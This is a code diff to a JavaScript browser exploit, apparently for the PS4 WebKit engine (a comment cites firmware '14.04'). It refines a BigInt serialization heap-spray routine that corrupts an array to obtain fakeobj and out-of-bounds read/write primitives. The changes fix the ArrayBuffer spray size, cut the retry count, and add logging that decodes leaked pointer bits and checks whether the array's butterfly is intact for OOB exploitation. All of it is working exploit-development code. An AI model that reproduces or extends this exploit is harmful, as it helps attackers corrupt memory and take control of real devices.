@@ -444,21 +444,21 @@ var arw = {
     logger.debug('fake_addr=' + fake_addr);
 
     // --- BigInt SSV fakeobj ---
-    var AB_SIZES = [0x200000, 0x100000, 0x80000, 0x400000];
-    var MAX_ATTEMPTS = 20;
+    var AB_SIZE = 0x40000; // 256KB — proven to not OOM on PS4 14.04
+    var MAX_ATTEMPTS = 5;
     var _convBuf = new ArrayBuffer(8);
     var _convF64 = new Float64Array(_convBuf);
     var _convU32 = new Uint32Array(_convBuf);
 
-    function ssvFakeobj(addr, abSize) {
+    function ssvCorrupt(addr) {
       var crafted = new Array(0x10000);
       var sprayLen = crafted.length - 3;
       var spray = new Array(sprayLen);
 
       var si = 0;
       spray[si++] = BigInt(1);
-      spray[si++] = new ArrayBuffer(abSize);
-      spray[si++] = new ArrayBuffer(abSize);
+      spray[si++] = new ArrayBuffer(AB_SIZE);
+      spray[si++] = new ArrayBuffer(AB_SIZE);
       for (; si < sprayLen; si++) spray[si] = {};
 
       crafted[0] = spray;
@@ -491,59 +491,89 @@ var arw = {
         throw new Error('no-corruption');
       }
 
-      var cLen = corrupted.length;
-
-      // Diagnostic: check in-bounds elements
-      var c0t = typeof corrupted[0];
-      var c1t = typeof corrupted[1];
-      var c2 = corrupted[2];
-      var c2t = typeof c2;
-      var ctrl = corrupted[corrupted.length > 0xfffa ? 0xfffa : corrupted.length - 1];
-
-      // If c2 is a number, decode its pointer value
-      var c2info = '';
-      if (c2t === 'number') {
-        _convF64[0] = c2;
-        c2info = ' bits=0x' + _convU32[1].toString(16) + _convU32[0].toString(16);
-      }
-
-      logger.debug('len=0x' + cLen.toString(16) +
-        ' c0=' + c0t + ' c1=' + c1t + ' c2=' + c2t + c2info +
-        ' ctrl=' + ctrl + ' ab=' + (abSize/1024) + 'KB');
-
-      if (c2t !== 'object' || c2 === null) {
-        // Scan for any object in nearby indices
-        var objIdx = -1;
-        for (var idx = 0; idx < 16; idx++) {
-          var v = corrupted[idx];
-          if (v !== null && v !== undefined && typeof v === 'object') {
-            objIdx = idx;
-            logger.debug('  found object at [' + idx + ']');
-            break;
-          }
-        }
-        corrupted = null;
-        throw new Error('c2-not-object c2=' + c2t + c2info + ' objAt=' + objIdx);
-      }
-
-      return c2;
+      return corrupted;
     }
 
-    // --- retry loop with escalating AB sizes ---
-    logger.info('Starting BigInt SSV fakeobj (' + MAX_ATTEMPTS + ' attempts, ' + AB_SIZES.length + ' AB sizes)...');
+    // --- diagnostic + exploitation loop ---
+    logger.info('Starting BigInt SSV (up to ' + MAX_ATTEMPTS + ' attempts, AB=' + (AB_SIZE/1024) + 'KB)...');
     var fake = null;
     var lastErr = '';
     for (var attempt = 0; attempt < MAX_ATTEMPTS; attempt++) {
-      var abSize = AB_SIZES[attempt % AB_SIZES.length];
       try {
-        fake = ssvFakeobj(fake_addr, abSize);
-        logger.info('fakeobj returned OBJECT on attempt ' + (attempt+1) + '!');
-        break;
+        var corrupted = ssvCorrupt(fake_addr);
+        var cLen = corrupted.length;
+
+        // Detailed diagnostics for every element type
+        var c0 = corrupted[0], c0t = typeof c0;
+        var c1 = corrupted[1], c1t = typeof c1;
+        var c2 = corrupted[2], c2t = typeof c2;
+        var c3 = corrupted[3], c3t = typeof c3;
+
+        // Decode number values as raw bits
+        function decodeBits(v) {
+          if (typeof v !== 'number') return '';
+          _convF64[0] = v;
+          return '0x' + ('00000000' + _convU32[1].toString(16)).slice(-8) +
+                        ('00000000' + _convU32[0].toString(16)).slice(-8);
+        }
+
+        // Check control value at expected index
+        var ctrl = corrupted[0xfffa];
+        var ctrlt = typeof ctrl;
+
+        logger.info('=== ATTEMPT ' + (attempt+1) + ' ===');
+        logger.info('len=0x' + cLen.toString(16) + ' (' + cLen + ')');
+        logger.info('c[0] type=' + c0t + (c0t === 'number' ? ' bits=' + decodeBits(c0) : ''));
+        logger.info('c[1] type=' + c1t + (c1t === 'number' ? ' bits=' + decodeBits(c1) : ''));
+        logger.info('c[2] type=' + c2t + (c2t === 'number' ? ' bits=' + decodeBits(c2) : '') +
+          (c2t === 'object' && c2 !== null ? ' isArray=' + Array.isArray(c2) : ''));
+        logger.info('c[3] type=' + c3t + (c3t === 'number' ? ' bits=' + decodeBits(c3) : ''));
+        logger.info('c[0xfffa]=' + ctrl + ' type=' + ctrlt);
+
+        // Scan for objects in first 16 elements
+        var objIndices = [];
+        for (var idx = 0; idx < 16; idx++) {
+          var v = corrupted[idx];
+          if (v !== null && v !== undefined && typeof v === 'object') {
+            objIndices.push(idx);
+          }
+        }
+        logger.info('objects at indices: ' + (objIndices.length > 0 ? objIndices.join(',') : 'NONE'));
+
+        // Check a few OOB elements
+        if (cLen > 0x10000) {
+          var oob1 = corrupted[0x10000], oob1t = typeof oob1;
+          var oob2 = corrupted[0x10100], oob2t = typeof oob2;
+          var oob3 = corrupted[0x20000], oob3t = typeof oob3;
+          logger.info('OOB: [0x10000]=' + oob1t + ' [0x10100]=' + oob2t + ' [0x20000]=' + oob3t);
+          if (oob1t === 'number') logger.info('  [0x10000] bits=' + decodeBits(oob1));
+        }
+
+        // KEY DIAGNOSTIC: if c[0] is object (spray array) and c[0xfffa] is -64000,
+        // then butterfly pointer is CORRECT and only length was corrupted → OOB available
+        if (c0t === 'object' && ctrl === -64000) {
+          logger.info('BUTTERFLY INTACT — OOB exploitation possible');
+        } else if (c0t !== 'object') {
+          logger.info('BUTTERFLY CORRUPTED — c0 not object');
+        }
+
+        // If c2 is an object, try to use it as fakeobj
+        if (c2t === 'object' && c2 !== null) {
+          fake = c2;
+          logger.info('Got fakeobj at c[2]!');
+          break;
+        }
+
+        corrupted = null;
+        throw new Error('c2=' + c2t);
+
       } catch(e) {
         lastErr = e.message;
-        logger.debug('attempt ' + (attempt+1) + ': ' + lastErr);
+        if (lastErr !== 'c2=' + (typeof null)) {
+          logger.debug('attempt ' + (attempt+1) + ' error: ' + lastErr);
+        }
         fake = null;
-        await new Promise(function(r) { setTimeout(r, 300); });
+        await new Promise(function(r) { setTimeout(r, 500); });
       }
     }
 
